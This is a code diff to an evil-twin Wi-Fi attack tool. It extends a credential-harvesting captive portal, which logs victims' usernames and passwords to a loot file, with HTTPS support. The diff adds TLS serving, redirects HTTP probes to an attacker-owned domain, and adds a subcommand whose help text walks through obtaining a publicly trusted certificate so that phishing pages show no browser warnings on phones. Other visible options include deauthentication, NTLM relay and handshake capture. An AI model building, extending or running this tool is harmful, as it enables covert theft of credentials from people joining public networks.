@@ -14,6 +14,7 @@ import atexit
 import os
 import re
 import signal
+import ssl
 import subprocess
 import sys
 import threading
@@ -378,12 +379,13 @@ button{{width:95%;padding:10px;margin-top:12px;background:#1877f2;color:#fff;bor
 class PortalHandler(BaseHTTPRequestHandler):
     loot_path = "/dev/null"
     essid = "WiFi"
+    redirect_to = None    # set on the HTTP handler when HTTPS portal is on
 
     def log_message(self, fmt, *a):
         pass
 
     def _serve(self, msg=""):
-        page = PORTAL_PAGE.format(essid=PortalHandler.essid, msg=msg)
+        page = PORTAL_PAGE.format(essid=self.essid, msg=msg)
         body = page.encode()
         self.send_response(200)
         self.send_header("Content-Type", "text/html")
@@ -393,6 +395,14 @@ class PortalHandler(BaseHTTPRequestHandler):
 
     def do_GET(self):
         # captive portal probes: answer anything with the portal
+        if self.redirect_to:
+            # HTTPS mode: bounce HTTP probes to our real domain, which has a
+            # publicly-trusted cert - the browser shows no warnings
+            self.send_response(302)
+            self.send_header("Location", "https://%s/" % self.redirect_to)
+            self.send_header("Content-Length", "0")
+            self.end_headers()
+            return
         self._serve()
 
     def do_POST(self):
@@ -405,17 +415,24 @@ class PortalHandler(BaseHTTPRequestHandler):
         line = "[%s] portal user=%s password=%s (ua=%s ip=%s)" % (
             stamp, user, pw, ua, self.client_address[0])
         print("[+] " + line)
-        with open(PortalHandler.loot_path, "a") as fd:
+        with open(self.loot_path, "a") as fd:
             fd.write(line + "\n")
         self._serve('<p class="ok">Connected! You may close this page.</p>')
 
 
 class PortalServer:
-    def __init__(self, essid, loot_path, port=80):
-        PortalHandler.essid = essid
-        PortalHandler.loot_path = loot_path
-        self.httpd = ThreadingHTTPServer(("0.0.0.0", port), PortalHandler)
-        self.thread = threading.Thread(target=self.httpd.serve_forever, daemon=True)
+    def __init__(self, essid, loot_path, port=80, handler_cls=PortalHandler,
+                 tls_cert=None, tls_key=None):
+        handler_cls.essid = essid
+        handler_cls.loot_path = loot_path
+        self.httpd = ThreadingHTTPServer(("0.0.0.0", port), handler_cls)
+        if tls_cert:
+            ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+            ctx.load_cert_chain(tls_cert, tls_key)
+            self.httpd.socket = ctx.wrap_socket(self.httpd.socket,
+                                                server_side=True)
+        self.thread = threading.Thread(target=self.httpd.serve_forever,
+                                       daemon=True)
 
     def start(self):
         self.thread.start()
@@ -474,6 +491,14 @@ def cmd_run(args):
         die("--negotiate gtc_downgrade requires --auth wpa-eap")
     if args.portal and args.auth != "open":
         die("--portal requires --auth open")
+    if args.portal_domain:
+        if not args.portal:
+            die("--portal-domain requires --portal")
+        if not (args.portal_cert and args.portal_key):
+            die("--portal-domain requires --portal-cert and --portal-key")
+        for f in (args.portal_cert, args.portal_key):
+            if not os.path.exists(f):
+                die("portal cert file not found: %s" % f)
 
     ts = datetime.now().strftime("%Y%m%d-%H%M%S")
     conf = os.path.join(RUN_DIR, "hostapd-%s.conf" % ts)
@@ -497,7 +522,7 @@ def cmd_run(args):
     run(["ip", "link", "set", "dev", args.iface, "up"])
 
     children = []       # (name, Popen)
-    portal = None
+    portal_servers = []
     pcap_path = None
 
     def cleanup():
@@ -511,9 +536,10 @@ def cmd_run(args):
                 except Exception:
                     pass
             print("[*] stopped %s" % name)
-        if portal:
-            portal.stop()
-            print("[*] stopped portal http server")
+        for srv in portal_servers:
+            srv.stop()
+        if portal_servers:
+            print("[*] stopped portal http(s) server(s)")
         if pcap_path:
             convert_pcap(pcap_path, ts)
         run(["ip", "link", "set", "dev", args.iface, "down"])
@@ -549,9 +575,28 @@ def cmd_run(args):
         dnsmasq_log = os.path.join(LOG_DIR, "dnsmasq-%s.log" % ts)
         children.append(("dnsmasq", start_dnsmasq(
             args.iface, os.path.join(RUN_DIR, "dnsmasq-%s.conf" % ts), dnsmasq_log)))
-        portal = PortalServer(args.essid, loot)
-        portal.start()
-        print("[*] captive portal on http://%s (dhcp 10.87.0.50-150)" % PORTAL_NET)
+        if args.portal_domain:
+            # HTTP: 302 probes to our real domain; HTTPS: serve the portal
+            # with a publicly-trusted cert - clients see zero warnings
+            redir_cls = type("PortalRedirectHandler", (PortalHandler,), {})
+            redir_cls.redirect_to = args.portal_domain
+            http_srv = PortalServer(args.essid, loot, 80, handler_cls=redir_cls)
+            http_srv.start()
+            portal_servers.append(http_srv)
+            tls_srv = PortalServer(args.essid, loot, 443,
+                                   handler_cls=PortalHandler,
+                                   tls_cert=args.portal_cert,
+                                   tls_key=args.portal_key)
+            tls_srv.start()
+            portal_servers.append(tls_srv)
+            print("[*] captive portal: HTTP probes redirect to https://%s "
+                  "(dhcp 10.87.0.50-150)" % args.portal_domain)
+        else:
+            http_srv = PortalServer(args.essid, loot)
+            http_srv.start()
+            portal_servers.append(http_srv)
+            print("[*] captive portal on http://%s (dhcp 10.87.0.50-150)" %
+                  PORTAL_NET)
         if args.responder:
             require_bin("/usr/sbin/responder", "responder")
             resp_log = os.path.join(LOG_DIR, "responder-%s.log" % ts)
@@ -1802,6 +1847,76 @@ def cmd_ntlm_relay(args):
 
 
 # ---------------------------------------------------------------------------
+# portal-cert subcommand: real (publicly-trusted) cert for the HTTPS portal
+# ---------------------------------------------------------------------------
+
+PORTAL_CERT_PATH = os.path.join(CERTS_DIR, "portal-fullchain.pem")
+PORTAL_KEY_PATH = os.path.join(CERTS_DIR, "portal-privkey.pem")
+
+PORTAL_CERT_HOWTO = """
+Zero-warning HTTPS portals need a cert for a domain YOU own (public CAs
+will never issue certs for captive.apple.com etc. - that is why vendor
+plugins charge for the plumbing, not for any secret):
+
+  1. Buy/own any cheap domain (or use one you have).
+  2. From ANY box with internet, issue a cert via DNS-01 (no ports needed
+     on this box):
+       certbot certonly --manual --preferred-challenges dns -d portal.<domain>
+     (or acme.sh --issue --dns -d portal.<domain> with your provider API)
+  3. Import it here:
+       %(tool)s portal-cert --import-cert \\
+         /etc/letsencrypt/live/portal.<domain>/fullchain.pem \\
+         --import-key /etc/letsencrypt/live/portal.<domain>/privkey.pem
+  4. Run the portal:
+       %(tool)s run --auth open --portal --portal-domain portal.<domain> \\
+         --portal-cert %(cert)s --portal-key %(key)s
+
+Renew every ~90 days (repeat steps 2-3; certbot renewal hooks can scp it).
+The AP's dnsmasq already wildcard-resolves every hostname to the portal
+IP, so clients reach https://portal.<domain> -> us, and the cert matches
+the URL bar - no browser warnings, even in iOS/Android CNA windows.
+"""
+
+
+def cmd_portal_cert(args):
+    require_bin(OPENSSL_BIN, "openssl")
+    if args.import_cert or args.import_key:
+        if not (args.import_cert and args.import_key):
+            die("--import needs both --import-cert and --import-key")
+        for f in (args.import_cert, args.import_key):
+            if not os.path.exists(f):
+                die("file not found: %s" % f)
+        p = subprocess.run([OPENSSL_BIN, "x509", "-in", args.import_cert,
+                            "-noout", "-subject", "-enddate"],
+                           capture_output=True, text=True)
+        if p.returncode != 0:
+            die("not a valid certificate: %s" % args.import_cert)
+        import shutil
+        shutil.copy(args.import_cert, PORTAL_CERT_PATH)
+        shutil.copy(args.import_key, PORTAL_KEY_PATH)
+        os.chmod(PORTAL_KEY_PATH, 0o600)
+        print("[+] imported portal cert -> %s" % PORTAL_CERT_PATH)
+        print("    %s" % p.stdout.strip().replace("\n", "\n    "))
+        print("[*] use with: run --portal --portal-domain <domain> "
+              "--portal-cert %s --portal-key %s"
+              % (PORTAL_CERT_PATH, PORTAL_KEY_PATH))
+        return
+
+    if not args.domain:
+        die("need --domain (self-signed fallback) or --import-cert/--import-key")
+    run([OPENSSL_BIN, "req", "-x509", "-newkey", "rsa:2048", "-nodes",
+         "-keyout", PORTAL_KEY_PATH, "-out", PORTAL_CERT_PATH,
+         "-days", "365", "-subj", "/CN=%s" % args.domain], check=True)
+    os.chmod(PORTAL_KEY_PATH, 0o600)
+    print("[+] self-signed portal cert written for %s" % args.domain)
+    print("[!] self-signed = browser WARNINGS. For a zero-warning portal,")
+    print("    get a real Let's Encrypt cert via DNS-01:")
+    print(PORTAL_CERT_HOWTO % {"tool": os.path.basename(sys.argv[0]),
+                               "cert": PORTAL_CERT_PATH,
+                               "key": PORTAL_KEY_PATH})
+
+
+# ---------------------------------------------------------------------------
 # CLI
 # ---------------------------------------------------------------------------
 
@@ -1839,6 +1954,15 @@ def main():
                    help="known-beacons mode: only advertise these SSIDs")
     r.add_argument("--portal", action="store_true",
                    help="captive portal (open networks): dhcp+dns+http, logs creds")
+    r.add_argument("--portal-domain",
+                   help="your real domain for a zero-warning HTTPS portal "
+                        "(needs --portal-cert/--portal-key)")
+    r.add_argument("--portal-cert",
+                   help="fullchain PEM for the HTTPS portal "
+                        "(default: %s)" % PORTAL_CERT_PATH)
+    r.add_argument("--portal-key",
+                   help="privkey PEM for the HTTPS portal "
+                        "(default: %s)" % PORTAL_KEY_PATH)
     r.add_argument("--capture", action="store_true",
                    help="capture EAPOL handshakes (wpa-psk), convert to 22000 on stop")
     r.add_argument("--cloaking", default="none", choices=["none", "full", "zeroes"],
@@ -1920,6 +2044,13 @@ def main():
                      help="respond to any probe so nearby clients find us")
     idp.set_defaults(func=cmd_idents)
 
+    pc = sub.add_parser("portal-cert",
+                        help="import or generate the HTTPS captive portal cert")
+    pc.add_argument("--domain", help="domain for self-signed fallback cert")
+    pc.add_argument("--import-cert", help="real fullchain.pem to import (DNS-01)")
+    pc.add_argument("--import-key", help="matching privkey.pem to import")
+    pc.set_defaults(func=cmd_portal_cert)
+
     d = sub.add_parser("deauth", help="deauthenticate clients off the real AP")
     d.add_argument("-i", "--iface", required=True, help="iface to use (switched to monitor)")
     d.add_argument("-b", "--bssid", help="real AP BSSID (deauths its clients)")
@@ -1979,6 +2110,9 @@ def main():
     args = ap.parse_args()
     if getattr(args, "known_ssids", None):
         args.known_ssids = [s for s in args.known_ssids if s]
+    if getattr(args, "portal_domain", None):
+        args.portal_cert = args.portal_cert or PORTAL_CERT_PATH
+        args.portal_key = args.portal_key or PORTAL_KEY_PATH
     args.func(args)
 
 
